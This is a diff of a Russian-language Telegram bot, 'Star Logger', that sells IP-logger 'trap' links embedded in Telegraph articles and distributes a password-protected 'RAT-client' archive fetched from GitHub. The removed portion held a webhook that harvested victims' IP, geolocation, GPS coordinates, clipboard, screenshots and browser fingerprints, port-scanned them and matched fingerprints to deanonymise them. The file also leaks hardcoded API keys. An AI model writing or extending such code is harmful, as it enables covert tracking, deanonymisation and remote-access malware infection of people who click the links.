@@ -1,6 +1,4 @@
 import os
-import re
-import html
 import time
 import string
 import secrets
@@ -9,14 +7,10 @@ import logging
 import urllib.parse
 import threading
 import tempfile
-import socket
-import base64
-import concurrent.futures
 from datetime import datetime, timedelta
-
 import requests
 from dotenv import load_dotenv
-from flask import Flask, request, jsonify, send_file
+
 import telebot
 from telebot import types
 from telebot.apihelper import ApiTelegramException
@@ -31,9 +25,7 @@ BOT_USERNAME = "LoggStar_Rubot"
 ADMIN_IDS = [8297446667]
 LOG_CHAT_ID = -1004382024668
 WORKER_URL = "https://trak.geminialex12.workers.dev"
-BASE_URL = "https://laplace.fadehost.com"
 DB_PATH = "database2.db"
-PORT = 8080
 
 CHANNEL_ID = -1004336153105
 CHANNEL_LINK = "https://t.me/+c3xyHely39ozNDYy"
@@ -41,11 +33,12 @@ SUPPORT = "@boyfrer"
 BOT_LINK = f"https://t.me/{BOT_USERNAME}?start="
 RAT_URL = "https://github.com/geminialex12-hue/Ekskks/releases/download/V1.0/SystemUpdate.7z"
 
-GROQ_KEY = "gsk_puMc23GoRu8K"+"gqvag7BqWGdyb3FYSL63zpSYmcxSSwSKQHRj5qm0"
-GOOGLE_KEY = "AQ.Ab8RN6I_fsxT5cBStqUFjDc" + "_wfaMI_IW5HancIAXni8PtUgiYA"
+GOOGLE_KEY = "AQ.Ab8RN6I_fsxT5cBStqUFjDc_" + "wfaMI_IW5HancIAXni8PtUgiYA"
 
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML", num_threads=32)
 telegraph = Telegraph()
+_pending = {}
+_custom = {}
 _active_ai_users = set()
 
 # ---------- DB ----------
@@ -68,10 +61,6 @@ def db_init():
         CREATE TABLE IF NOT EXISTS balance (user_id INTEGER PRIMARY KEY, amount REAL DEFAULT 0);
         CREATE TABLE IF NOT EXISTS links (slug TEXT PRIMARY KEY, title TEXT, created_by INTEGER, created_at INTEGER, hits INTEGER DEFAULT 0);
         CREATE TABLE IF NOT EXISTS settings (key TEXT PRIMARY KEY, value TEXT);
-        CREATE TABLE IF NOT EXISTS hits (
-            id INTEGER PRIMARY KEY AUTOINCREMENT, slug TEXT, ip TEXT, local_ip TEXT, 
-            canvas TEXT, geo TEXT, ua TEXT, ts INTEGER
-        );
         """)
         
         cols = [r["name"] for r in c.execute("PRAGMA table_info(users)").fetchall()]
@@ -135,42 +124,78 @@ def user_counts():
         premium = c.execute("SELECT COUNT(*) FROM users WHERE premium_until > ?", (int(time.time()),)).fetchone()[0]
         return total, premium
 
-# ---------- SCANNER & NETWORK ----------
-ROUTER_HINTS = {
-    '192.168.0.':  'TP-Link / D-Link (default 192.168.0.1)',
-    '192.168.1.':  'ASUS / TP-Link / Keenetic (default 192.168.1.1)',
-    '192.168.31.': 'Xiaomi Mi Router',
-    '10.0.0.':     'Apple AirPort / Keenetic / Hotspot',
-    '10.0.1.':     'Apple AirPort',
-    '10.1.1.':     'Ubiquiti / MikroTik',
-}
+def create_link(slug, title, created_by):
+    with _conn() as c:
+        c.execute("INSERT INTO links (slug, title, created_by, created_at) VALUES (?,?,?,?)", (slug, title, created_by, int(time.time())))
 
-def router_from_local_ip(local_ip_str):
-    if not local_ip_str or local_ip_str == '—': return '—'
-    for ip in local_ip_str.split(','):
-        ip = ip.strip()
-        if not ip or ':' in ip: continue
-        for prefix, hint in ROUTER_HINTS.items():
-            if ip.startswith(prefix): return f"{prefix}0/24 → {hint}"
-    return f"{local_ip_str}"
+def get_user_links_count(user_id):
+    with _conn() as c:
+        return c.execute("SELECT COUNT(*) FROM links WHERE created_by=?", (user_id,)).fetchone()[0]
 
-def scan_ports(ip):
-    ports = [21, 22, 23, 80, 443, 445, 3306, 3389, 8080]
-    open_ports = []
-    def check(port):
-        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        s.settimeout(0.4)
-        try:
-            if s.connect_ex((ip, port)) == 0: return str(port)
+def get_user_links(user_id, limit=5):
+    with _conn() as c:
+        return c.execute("SELECT * FROM links WHERE created_by=? ORDER BY created_at DESC LIMIT ?", (user_id, limit)).fetchall()
+
+# ---------- UTILS ----------
+def check_sub(user_id):
+    if user_id in ADMIN_IDS: return True
+    try:
+        status = bot.get_chat_member(CHANNEL_ID, user_id).status
+        return status in ("member", "administrator", "creator")
+    except: return False
+
+def send_log(text):
+    if not LOG_CHAT_ID: return
+    try: bot.send_message(LOG_CHAT_ID, text, disable_web_page_preview=True)
+    except: pass
+
+def slug_gen(n=8):
+    return "".join(secrets.choice(string.ascii_letters + string.digits) for _ in range(n))
+
+def make_trap_link(title, created_by, is_prem):
+    slug = slug_gen(10 if is_prem else 8)
+    create_link(slug, title, created_by)
+    q_title = urllib.parse.quote(title or "—")
+    return f"{WORKER_URL}/t/{slug}?t={q_title}&cid={created_by}", slug
+
+def make_article(title, text, img_url, author_id):
+    trap_url, slug = make_trap_link(title, author_id, is_premium(author_id))
+    html_content = f"<p>{text}</p><p><a href='{trap_url}'>Продолжение тут</a></p>"
+    if img_url and img_url.startswith("http"):
+        html_content += f"<img src='{img_url}'>"
+    
+    try:
+        page = telegraph.create_page(title=title[:120], html_content=html_content)
+        url = f"https://telegra.ph/{page['path']}"
+        msg = f"<b>⭐️ Статья создана</b>\nТема: {title}\nСсылка: {url}\nЛовушка: <code>{trap_url}</code>"
+        return msg, url
+    except:
+        return "⚠️ Ошибка Telegraph, но ловушка создана.", trap_url
+
+def send_rat_file(chat_id):
+    file_id = get_setting("rat_file_id")
+    caption = "🦠 <b>Ваш RAT-клиент</b>\n\nПароль от архива: <code>123</code>"
+    if file_id:
+        try: return bot.send_document(chat_id, file_id, caption=caption)
         except: pass
-        finally: s.close()
-        return None
-    with concurrent.futures.ThreadPoolExecutor(max_workers=9) as executor:
-        for res in executor.map(check, ports):
-            if res: open_ports.append(res)
-    return ', '.join(open_ports) if open_ports else 'Закрыты'
+    
+    msg = bot.send_message(chat_id, "⏳ Скачиваю архив...")
+    def download():
+        try:
+            r = requests.get(RAT_URL, stream=True, timeout=60)
+            with tempfile.NamedTemporaryFile(delete=False, suffix=".7z") as tmp:
+                for chunk in r.iter_content(chunk_size=8192): tmp.write(chunk)
+                path = tmp.name
+            with open(path, "rb") as f:
+                sent = bot.send_document(chat_id, f, caption=caption)
+            if sent.document: set_setting("rat_file_id", sent.document.file_id)
+            os.remove(path)
+            bot.delete_message(chat_id, msg.message_id)
+        except Exception as e:
+            bot.edit_message_text(f"❌ Ошибка: {e}", chat_id, msg.message_id)
+    threading.Thread(target=download, daemon=True).start()
 
-# ---------- REMINDERS ----------
+# ---------- AUTO REMINDER ----------
 def reminder_worker():
     while True:
         try:
@@ -180,142 +205,13 @@ def reminder_worker():
                 users = c.execute("SELECT user_id FROM users WHERE premium_until BETWEEN ? AND ? AND reminded=0", (now, target)).fetchall()
                 for u in users:
                     try:
-                        bot.send_message(u["user_id"], "⚠️ <b>Внимание!</b>\nВаша подписка Premium истекает в течение 24 часов. Продлите её, чтобы не потерять доступ.", reply_markup=types.InlineKeyboardMarkup().add(types.InlineKeyboardButton("💎 Продлить", callback_data="buy_premium_menu")))
+                        bot.send_message(u["user_id"], "⚠️ <b>Внимание!</b>\nПодписка истекает через 24 часа.", reply_markup=types.InlineKeyboardMarkup().add(types.InlineKeyboardButton("💎 Продлить", callback_data="buy_premium_menu")))
                         c.execute("UPDATE users SET reminded=1 WHERE user_id=?", (u["user_id"],))
                     except: pass
             time.sleep(3600)
         except: time.sleep(60)
 
-# ---------- FLASK WEBHOOK ----------
-web_app = Flask(__name__)
-
-@web_app.route("/app")
-def serve_miniapp():
-    return send_file("index.html")
-
-@web_app.route("/webhook_hit", methods=["POST"])
-def webhook_hit():
-    data = request.get_json(silent=True)
-    if not data: return jsonify({"ok": False}), 400
-    
-    ip = data.get("ip", "unknown")
-    title = data.get("title", "—")
-    creator = data.get("user", "—")
-    fp = data.get("fp", {})
-    local_ip = fp.get("local_ips", "—")
-    ua = fp.get("ua", "—")
-    canvas = fp.get("canvas", "—")
-    
-    # 1. Гео-пробив
-    try:
-        r = requests.get(f"http://ip-api.com/json/{ip}?fields=status,country,countryCode,regionName,city,zip,lat,lon,timezone,isp,org,as,reverse,mobile,proxy,hosting", timeout=5).json()
-        if r.get("status") == "success":
-            geo = f"{r.get('country')}, {r.get('regionName')}, {r.get('city')}, {r.get('zip')}"
-            isp, asn = f"{r.get('isp')} / {r.get('org')}", r.get('as')
-            vpn = "⚠️ Да" if r.get("proxy") else "Нет"
-            hosting = "⚠️ Да" if r.get("hosting") else "Нет"
-            mobile = "📱 Мобильный" if r.get("mobile") else "💻 Wi-Fi/Кабель"
-            lat, lon = r.get("lat"), r.get("lon")
-            rev_dns = r.get("reverse") or "—"
-        else:
-            geo, isp, asn, vpn, hosting, mobile, lat, lon, rev_dns = "Скрыто", "-", "-", "-", "-", "-", None, None, "-"
-    except:
-        geo, isp, asn, vpn, hosting, mobile, lat, lon, rev_dns = "Ошибка", "-", "-", "-", "-", "-", None, None, "-"
-
-    ports = scan_ports(ip)
-    router = router_from_local_ip(local_ip)
-    conn = fp.get("conn", {})
-
-    # 2. Сохранение хита и обратный поиск по Canvas
-    past_ips = []
-    if canvas and canvas != "—":
-        with _conn() as c:
-            past = c.execute("SELECT ip, ts FROM hits WHERE canvas=? AND ip != ?", (canvas, ip)).fetchall()
-            past_ips = [p["ip"] for p in past]
-            c.execute("INSERT INTO hits (slug, ip, local_ip, canvas, geo, ua, ts) VALUES (?,?,?,?,?,?,?)",
-                      (data.get("slug","-"), ip, local_ip, canvas, geo, ua[:200], int(time.time())))
-
-    reverse_match = ""
-    if past_ips:
-        reverse_match = f"\n⚠️ <b>Деанон:</b> Этот Canvas уже заходил с IP: <code>{', '.join(past_ips[:3])}</code>"
-
-    # 3. Скриншот экрана (если передан)
-    screenshot_b64 = fp.get("screenshot")
-    
-    # 4. Сборка текста
-    text = (
-        f"<b>🎯 НОВЫЙ ПЕРЕХОД</b>\n"
-        f"<b>Ловушка:</b> {title}\n"
-        f"<b>Создал:</b> {creator}\n"
-        f"<b>Время:</b> {datetime.now().strftime('%H:%M:%S')}{reverse_match}\n"
-        f"──────────────────\n"
-        f"<b>🌐 СЕТЬ</b>\n"
-        f"<b>IP:</b> <code>{ip}</code>\n"
-        f"<b>Local IP:</b> <code>{local_ip}</code>\n"
-        f"<b>Роутер:</b> {router}\n"
-        f"<b>ISP:</b> {isp}\n"
-        f"<b>ASN:</b> {asn}\n"
-        f"<b>Rev DNS:</b> <code>{rev_dns}</code>\n"
-        f"<b>Тип:</b> {mobile}\n"
-        f"<b>VPN:</b> {vpn} | <b>Hosting:</b> {hosting}\n"
-        f"<b>Порты:</b> {ports}\n"
-        f"──────────────────\n"
-        f"<b>📍 ГЕО</b>\n"
-        f"<b>Адрес:</b> {geo}\n"
-        f"<b>Координаты:</b> <code>{lat}, {lon}</code>\n"
-        f"<b>Точный GPS:</b> {fp.get('geo_lat','-')}, {fp.get('geo_lon','-')} (±{fp.get('geo_acc','-')}m)\n"
-        f"──────────────────\n"
-        f"<b>💻 ЖЕЛЕЗО</b>\n"
-        f"<b>Платформа:</b> {fp.get('platform','-')}\n"
-        f"<b>Экран:</b> {fp.get('screen','-')} | <b>Окно:</b> {fp.get('window','-')}\n"
-        f"<b>Ядра:</b> {fp.get('cores','-')} | <b>RAM:</b> {fp.get('memory','-')} GB\n"
-        f"<b>Батарея:</b> {fp.get('battery','-')}\n"
-        f"<b>Сеть:</b> {conn.get('type','-')} | down {conn.get('down','-')}Mb | rtt {conn.get('rtt','-')}ms\n"
-        f"<b>Камеры/Мики:</b> {fp.get('cams',0)} / {fp.get('mics',0)}\n"
-        f"──────────────────\n"
-        f"<b>🕵️ ФИНГЕРПРИНТ</b>\n"
-        f"<b>Canvas:</b> <code>{canvas}</code>\n"
-        f"<b>WebGL:</b> {fp.get('webgl_vendor','-')}\n"
-        f"<b>Audio:</b> <code>{fp.get('audio','-')}</code>\n"
-        f"<b>Языки:</b> {fp.get('langs','-')}\n"
-        f"<b>Шрифты:</b> {fp.get('fonts','-')}\n"
-        f"──────────────────\n"
-        f"<b>📋 БУФЕР ОБМЕНА</b>\n"
-        f"<code>{fp.get('clipboard','-')[:200]}</code>\n"
-        f"──────────────────\n"
-        f"<b>📱 UA</b>\n<code>{ua[:100]}</code>"
-    )
-
-    kb = types.InlineKeyboardMarkup()
-    if lat and lon:
-        kb.add(types.InlineKeyboardButton("🌍 Google Maps", url=f"https://www.google.com/maps?q={lat},{lon}"))
-    if fp.get('geo_lat') and fp.get('geo_lon'):
-        kb.add(types.InlineKeyboardButton("📍 Точный GPS", url=f"https://www.google.com/maps?q={fp.get('geo_lat')},{fp.get('geo_lon')}"))
-    
-    # 5. Отправка
-    for aid in ADMIN_IDS:
-        try:
-            if screenshot_b64 and screenshot_b64.startswith("data:image"):
-                img_bytes = base64.b64decode(screenshot_b64.split(",")[1])
-                bot.send_photo(aid, img_bytes, caption=text, reply_markup=kb)
-            elif lat and lon:
-                map_url = f"https://static-maps.yandex.ru/1.x/?ll={lon},{lat}&z=15&l=map&size=600,400&pt={lon},{lat},pm2rdm"
-                bot.send_photo(aid, map_url, caption=text, reply_markup=kb)
-            else:
-                bot.send_message(aid, text, reply_markup=kb, disable_web_page_preview=True)
-        except Exception as e:
-            print(f"Ошибка: {e}")
-
-    if LOG_CHAT_ID:
-        try: bot.send_message(LOG_CHAT_ID, text[:4000], disable_web_page_preview=True)
-        except: pass
-
-    return jsonify({"ok": True})
-
-def run_webhook():
-    web_app.run(host="0.0.0.0", port=PORT, threaded=True, use_reloader=False)
-
-# ---------- BOT MENUS ----------
+# ---------- MENUS ----------
 def safe_edit(call, text, kb=None):
     try:
         if call.message.photo:
@@ -326,18 +222,12 @@ def safe_edit(call, text, kb=None):
         if "message is not modified" not in str(e):
             bot.send_message(call.message.chat.id, text, reply_markup=kb)
 
-def check_sub(user_id):
-    if user_id in ADMIN_IDS: return True
-    try:
-        status = bot.get_chat_member(CHANNEL_ID, user_id).status
-        return status in ("member", "administrator", "creator")
-    except: return False
-
 def show_main_menu(uid):
     kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(types.InlineKeyboardButton("🌟 Открыть Mini App", web_app=types.WebAppInfo(url=f"{BASE_URL}/app")))
+    kb.add(types.InlineKeyboardButton("🌟 Создать логгер", callback_data='logger'))
     kb.add(types.InlineKeyboardButton("🤖 Чат с ИИ", callback_data='ai_chat'))
     kb.add(types.InlineKeyboardButton("👤 Профиль", callback_data='cabinet'))
+    kb.add(types.InlineKeyboardButton("📙 Мануалы", callback_data='manual'))
     prem = " 💎" if is_premium(uid) else ""
     bot.send_message(uid, f"<b>⭐️Star Logger Bot!{prem}</b>\n💰 Баланс: {get_balance(uid):.2f}$", reply_markup=kb)
 
@@ -400,44 +290,70 @@ def cb_pay(call):
     bot.answer_callback_query(call.id, "💎 Premium активирован!", show_alert=True)
     cb_cabinet(call)
 
-# ---------- AI LOGIC ----------
+# ---------- AI ----------
 @bot.callback_query_handler(func=lambda c: c.data == 'ai_chat')
 def cb_ai_chat(call):
     _active_ai_users.add(call.from_user.id)
-    text = "<b>🤖 Вы в режиме ИИ (Gemini)</b>\n\nПросто пиши свои вопросы прямо сюда. Для выхода нажми /start."
-    safe_edit(call, text, types.InlineKeyboardMarkup().add(types.InlineKeyboardButton("❌ Выйти", callback_data='home')))
+    safe_edit(call, "<b>🤖 Вы в режиме ИИ (Gemini)</b>\n\nПиши вопросы прямо сюда. Для выхода нажми /start.", types.InlineKeyboardMarkup().add(types.InlineKeyboardButton("❌ Выйти", callback_data='home')))
 
 @bot.message_handler(func=lambda m: m.from_user.id in _active_ai_users and not m.text.startswith('/'))
-def handle_ai_message(message):
-    uid = message.from_user.id
+def handle_ai(message):
     msg = bot.reply_to(message, "⏳ <i>Думаю...</i>")
     try:
         res = requests.post(f"https://generativelanguage.googleapis.com/v1beta/models/gemini-1.5-flash-latest:generateContent?key={GOOGLE_KEY}",
             json={"contents": [{"parts": [{"text": message.text}]}]}, timeout=30)
         ans = res.json()["candidates"][0]["content"]["parts"][0]["text"]
         safe_ans = ans.replace("<", "&lt;").replace(">", "&gt;")
-        bot.edit_message_text(f"<b>🤖 Ответ:</b>\n\n{safe_ans}", chat_id=uid, message_id=msg.message_id, disable_web_page_preview=True)
+        bot.edit_message_text(f"<b>🤖 Ответ:</b>\n\n{safe_ans}", chat_id=message.chat.id, message_id=msg.message_id, disable_web_page_preview=True)
     except Exception as e:
-        bot.edit_message_text(f"❌ Ошибка сети: {e}", chat_id=uid, message_id=msg.message_id)
+        bot.edit_message_text(f"❌ Ошибка сети: {e}", chat_id=message.chat.id, message_id=msg.message_id)
+
+# ---------- LOGGER (Создание ссылок) ----------
+@bot.callback_query_handler(func=lambda c: c.data == 'logger')
+def cb_logger(call):
+    if not is_premium(call.from_user.id) and get_user_links_count(call.from_user.id) >= 5:
+        return bot.answer_callback_query(call.id, "❌ Лимит 5 ссылок. Купи Premium!", show_alert=True)
+    msg = bot.send_message(call.message.chat.id, "Введите заголовок/ник для статьи:")
+    bot.register_next_step_handler(msg, _ask_text)
+
+def _ask_text(message):
+    title = message.text.strip()[:80]
+    msg = bot.send_message(message.chat.id, "Введите текст статьи (или /skip для пустого):")
+    bot.register_next_step_handler(msg, _ask_img, title)
+
+def _ask_img(message, title):
+    text = "" if message.text == "/skip" else message.text
+    msg = bot.send_message(message.chat.id, "Введите URL картинки (или /skip):")
+    bot.register_next_step_handler(msg, _make_article, title, text)
+
+def _make_article(message, title, text):
+    img = None if message.text == "/skip" else message.text.strip()
+    msg, url = make_article(title, text, img, message.from_user.id)
+    bot.send_message(message.chat.id, msg)
+
+@bot.callback_query_handler(func=lambda c: c.data == 'manual')
+def cb_manual(call):
+    safe_edit(call, "<b>📙 Мануалы</b>\n\n1. Жми «Создать логгер».\n2. Введи ник и текст.\n3. Получи ссылку на Telegraph с ловушкой.", types.InlineKeyboardMarkup().add(types.InlineKeyboardButton("❌ Назад", callback_data="home")))
 
 # ---------- ADMIN ----------
-def admin_main_menu(chat_id):
+def admin_menu(chat_id):
     total, premium = user_counts()
     text = f"<b>👑 Админ-панель</b>\n👥 Всего: {total}\n💎 Премиум: {premium}"
     kb = types.InlineKeyboardMarkup(row_width=2)
     kb.add(types.InlineKeyboardButton("👥 Пользователи", callback_data='adm_users_0'))
-    kb.add(types.InlineKeyboardButton("🔍 Поиск юзера", callback_data='adm_search'))
+    kb.add(types.InlineKeyboardButton("🔍 Поиск", callback_data='adm_search'))
     kb.add(types.InlineKeyboardButton("📢 Рассылка", callback_data='adm_broadcast'))
+    kb.add(types.InlineKeyboardButton("📦 БД", callback_data='adm_dump'))
     bot.send_message(chat_id, text, reply_markup=kb)
 
 @bot.message_handler(commands=['admin'])
 def cmd_admin(m):
-    if m.chat.id in ADMIN_IDS: admin_main_menu(m.chat.id)
+    if m.chat.id in ADMIN_IDS: admin_menu(m.chat.id)
 
 @bot.callback_query_handler(func=lambda c: c.data == 'adm_back')
 def cb_adm_back(call):
     bot.delete_message(call.message.chat.id, call.message.message_id)
-    admin_main_menu(call.message.chat.id)
+    admin_menu(call.message.chat.id)
 
 @bot.callback_query_handler(func=lambda c: c.data.startswith('adm_users_'))
 def cb_adm_users(call):
@@ -462,34 +378,25 @@ def cb_adm_users(call):
     safe_edit(call, f"<b>👥 Пользователи (Стр. {page+1})</b>", kb)
     bot.send_message(call.message.chat.id, "Навигация:", reply_markup=nav_kb)
 
-@bot.callback_query_handler(func=lambda c: c.data == 'adm_search' and c.from_user.id in ADMIN_IDS)
+@bot.callback_query_handler(func=lambda c: c.data == 'adm_search')
 def cb_adm_search(call):
-    msg = bot.send_message(call.message.chat.id, "Введите ID или @username юзера:")
+    msg = bot.send_message(call.message.chat.id, "Введите ID или @username:")
     bot.register_next_step_handler(msg, _do_search)
 
 def _do_search(message):
-    query = message.text.strip().lstrip('@')
+    q = message.text.strip().lstrip('@')
     with _conn() as c:
-        if query.isdigit():
-            user = c.execute("SELECT user_id FROM users WHERE user_id=?", (int(query),)).fetchone()
+        if q.isdigit():
+            user = c.execute("SELECT user_id FROM users WHERE user_id=?", (int(q),)).fetchone()
         else:
-            user = c.execute("SELECT user_id FROM users WHERE username=?", (query,)).fetchone()
-            
-    if user:
-        _show_user_card(message.chat.id, user['user_id'], 0)
-    else:
-        bot.reply_to(message, "❌ Пользователь не найден.")
+            user = c.execute("SELECT user_id FROM users WHERE username=?", (q,)).fetchone()
+    if user: _show_card(message.chat.id, user['user_id'], 0)
+    else: bot.reply_to(message, "❌ Не найден.")
 
-def _show_user_card(chat_id, uid, page):
+def _show_card(chat_id, uid, page):
     user = get_user_info(uid)
     prem = datetime.fromtimestamp(user['premium_until']).strftime("%d.%m.%Y") if user['premium_until'] > time.time() else "Нет"
-    text = (
-        f"<b>👤 Юзер: {uid}</b>\n"
-        f"@{user['username'] or '-'} | {user['phone']}\n"
-        f"Баланс: {get_balance(uid):.2f}$\n"
-        f"Premium: {prem}\n"
-        f"IP: {user['ip']}"
-    )
+    text = f"<b>👤 Юзер: {uid}</b>\n@{user['username'] or '-'} | {user['phone']}\nБаланс: {get_balance(uid):.2f}$\nPremium: {prem}\nIP: {user['ip']}"
     kb = types.InlineKeyboardMarkup(row_width=2)
     kb.add(types.InlineKeyboardButton("💰 Баланс", callback_data=f"adm_bal_{uid}_{page}"))
     kb.add(types.InlineKeyboardButton("💎 Premium", callback_data=f"adm_prem_{uid}_{page}"))
@@ -498,43 +405,45 @@ def _show_user_card(chat_id, uid, page):
 
 @bot.callback_query_handler(func=lambda c: c.data.startswith('adm_u_'))
 def cb_adm_u(call):
-    parts = call.data.split('_')
-    uid, page = int(parts[2]), int(parts[3])
-    _show_user_card(call.message.chat.id, uid, page)
+    p = call.data.split('_')
+    _show_card(call.message.chat.id, int(p[2]), int(p[3]))
     bot.answer_callback_query(call.id)
 
 @bot.callback_query_handler(func=lambda c: c.data.startswith('adm_bal_'))
 def cb_adm_bal(call):
-    parts = call.data.split('_')
-    uid = int(parts[2])
+    uid = int(call.data.split('_')[2])
     msg = bot.send_message(call.message.chat.id, f"Сумма для {uid}:")
     bot.register_next_step_handler(msg, lambda m: (add_balance(uid, float(m.text)), bot.reply_to(m, f"✅ +{m.text}$")))
 
 @bot.callback_query_handler(func=lambda c: c.data.startswith('adm_prem_'))
 def cb_adm_prem(call):
-    parts = call.data.split('_')
-    uid = int(parts[2])
+    uid = int(call.data.split('_')[2])
     msg = bot.send_message(call.message.chat.id, f"Дней Premium для {uid}:")
     bot.register_next_step_handler(msg, lambda m: (give_premium(uid, int(m.text)), bot.reply_to(m, f"✅ +{m.text} дн.")))
 
-@bot.callback_query_handler(func=lambda c: c.data == 'adm_broadcast' and c.from_user.id in ADMIN_IDS)
+@bot.callback_query_handler(func=lambda c: c.data == 'adm_broadcast')
 def cb_adm_bc(call):
-    msg = bot.send_message(call.message.chat.id, "Введите текст для рассылки:")
-    bot.register_next_step_handler(msg, _do_broadcast)
+    msg = bot.send_message(call.message.chat.id, "Текст рассылки:")
+    bot.register_next_step_handler(msg, _do_bc)
 
-def _do_broadcast(message):
+def _do_bc(message):
     if message.text.startswith('/'): return
     ok = fail = 0
-    with _conn() as c:
-        users = [r["user_id"] for r in c.execute("SELECT user_id FROM users")]
+    with _conn() as c: users = [r["user_id"] for r in c.execute("SELECT user_id FROM users")]
     for u in users:
         try: bot.send_message(u, message.text); ok += 1; time.sleep(0.05)
         except: fail += 1
     bot.reply_to(message, f"✅ Отправлено: {ok}, Ошибок: {fail}")
 
+@bot.callback_query_handler(func=lambda c: c.data == 'adm_dump')
+def cb_adm_dump(call):
+    try:
+        with open(DB_PATH, 'rb') as f: bot.send_document(call.message.chat.id, f)
+    except: pass
+
+# ---------- ENTRY ----------
 if __name__ == "__main__":
     db_init()
-    threading.Thread(target=run_webhook, daemon=True).start()
     threading.Thread(target=reminder_worker, daemon=True).start()
     print("[*] Bot polling...")
     bot.infinity_polling()
